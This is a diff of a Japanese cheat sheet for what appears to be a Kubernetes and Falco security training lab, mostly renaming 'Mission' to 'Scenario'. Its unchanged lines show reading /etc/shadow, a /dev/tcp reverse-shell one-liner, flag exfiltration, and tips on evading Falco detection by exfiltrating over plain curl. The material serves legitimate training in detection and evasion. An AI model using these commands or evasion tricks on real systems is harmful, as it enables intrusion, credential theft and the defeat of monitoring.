@@ -6,8 +6,8 @@
 
 !!! tip "使い方"
     ワークスペース(Web ターミナル)と、この 1 ページを並べて開いておくと快適です。
-    各ミッションのブリーフィング・段階的なヒント(気付き → 概要 → 解答、
-    開くと減点)は STORY タブ(ミッションページ)で確認できます。
+    各 Scenario のブリーフィング・段階的なヒント(気付き → 概要 → 解答、
+    開くと減点)は STORY タブ(Scenario のページ)で確認できます。
 
 ---
 
@@ -38,7 +38,7 @@ hostname                        # Pod 名 = 自分のワークスペース
 ## 1. Kubernetes / API サーバ偵察
 
 侵入直後、Pod の中から Kubernetes API に触れて環境を把握するときに使います
-(Mission 01)。
+(Scenario 01)。
 
 ```bash
 # API サーバに触れる(自己署名証明書なので -k / --no-check-certificate)
@@ -64,7 +64,7 @@ cat /var/run/secrets/kubernetes.io/serviceaccount/namespace
 
 ## 2. ファイル探索・読み取り
 
-機密ファイルを見つけて読むための基本(Mission 02 / 04 ほか)。
+機密ファイルを見つけて読むための基本(Scenario 02 / 04 ほか)。
 
 ```bash
 # 探す
@@ -84,18 +84,18 @@ hexdump -C /path/to/blob | head      # 16 進ダンプ(util-linux)
 ```
 
 !!! warning "検知される読み方 / されない読み方"
-    Mission 02 のような **trigger** 課題では `cat /etc/shadow` のように
+    Scenario 02 のような **trigger** 課題では `cat /etc/shadow` のように
     素直に読むと狙いどおり検知されます。
-    Mission 03 / 05 のような **evade** 課題では「同じ中身を、検知されない
+    Scenario 03 / 05 のような **evade** 課題では「同じ中身を、検知されない
     読み方で取り出す」のがテーマです。段階的なヒントは `/journey` の
-    各ミッションページ、判定ロジックは [Falco の観測ポイント](#7-falco) を参照。
+    各 Scenario のページ、判定ロジックは [Falco の観測ポイント](#7-falco) を参照。
 
 ---
 
 ## 3. プロセス / システム調査
 
 「Falco が何を見ているか」を理解するために、自分のプロセスや `/proc` を
-観察します(Mission 03 / 05 / 07 の発想の土台)。
+観察します(Scenario 03 / 05 / 07 の発想の土台)。
 
 ```bash
 ps aux                          # プロセス一覧(procps)
@@ -134,7 +134,7 @@ busybox ベースのシェルは multicall バイナリで `argv[0]` から挙�
 ## 4. リンク・inode 操作
 
 ファイル本体(inode)と、それを指すパスは別物です。ハードリンク/シンボリック
-リンクの違いは複数の課題で効いてきます(Mission 09 ほか)。
+リンクの違いは複数の課題で効いてきます(Scenario 09 ほか)。
 
 ```bash
 ln    /path/to/target /tmp/alias      # ハードリンク(同じ inode に別名)
@@ -148,7 +148,7 @@ readlink -f /tmp/alias                # シンボリックリンクの最終到�
 
 ## 5. ネットワーク / 送信
 
-外部との通信や、flag の持ち出し(exfil)に使います(Mission 08 / 10 ほか)。
+外部との通信や、flag の持ち出し(exfil)に使います(Scenario 08 / 10 ほか)。
 
 ```bash
 # HTTP クライアント
@@ -174,8 +174,8 @@ nslookup example.invalid <server>   # DNS サーバを指定する場合
 !!! warning "リバースシェルは「見えて」います"
     `bash -i >& /dev/tcp/host/port 0>&1` のような
     **標準入出力をソケットに向け直す** パターンは Falco の検知対象です
-    (Mission 08 の trigger はまさにこれを狙って発火させます)。
-    Mission 10 のように **持ち出しつつ回避** したい場面では、既存の
+    (Scenario 08 の trigger はまさにこれを狙って発火させます)。
+    Scenario 10 のように **持ち出しつつ回避** したい場面では、既存の
     HTTP クライアント(`curl`)で普通に POST するなど、fd を差し替えない
     経路を考えます。
 
@@ -194,6 +194,6 @@ evade 課題を解く鍵は「Falco が **何を見て** 判定しているか�
 | `proc.is_exe_upper_layer` | 実行ファイルが overlayfs の **上位層** にあるか | 実行時に置いた新規バイナリか、ベースイメージ由来か |
 | `evt.type` | syscall の種類(`open` / `connect` / `execve` …) | 何をした瞬間に見られているか |
 
-各ミッションが対象にしている **実際の Falco ルール** は、ミッションページの
-「検知ルール (Falco Rule)」節に掲載しています([ミッション一覧](missions/index.md))。
+各 Scenario が対象にしている **実際の Falco ルール** は、Scenario のページの
+「検知ルール (Falco Rule)」節に掲載しています([Scenario 一覧](missions/index.md))。
 ルール構文そのものを深掘りしたい場合は [参考資料](references.md) の公式ドキュメントへ。
